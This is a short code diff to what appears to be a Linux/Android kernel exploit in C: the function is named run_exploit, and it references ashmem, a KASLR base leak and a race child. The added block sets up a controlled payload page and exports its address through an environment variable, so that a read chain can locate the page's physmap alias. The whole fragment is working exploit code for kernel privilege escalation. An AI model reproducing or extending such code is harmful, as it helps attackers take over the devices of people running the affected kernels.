@@ -183,6 +183,20 @@ int run_exploit(int argc, char **argv) {
   init_ashmem_path();
 
   pin_to_core(CORE);
+  {
+    /* Controlled page whose physmap alias the read chain computes. The
+     * page is COW-shared with the race child, so the child walks the
+     * parent's page tables and finds this exact page. */
+    void *pl = mmap(NULL, 0x1000, PROT_READ | PROT_WRITE,
+                    MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (pl != MAP_FAILED) {
+      memset(pl, 0x41, 0x1000);
+      char vb[32];
+      snprintf(vb, sizeof(vb), "%llx", (unsigned long long)pl);
+      setenv("GHOSTLOCK_PAYVA", vb, 1);
+      pr_info("payload page va=%s\n", vb);
+    }
+  }
   if (!slide_leak_kernel_base()) {
     pr_error("slide kaslr leak failed\n");
     return 1;
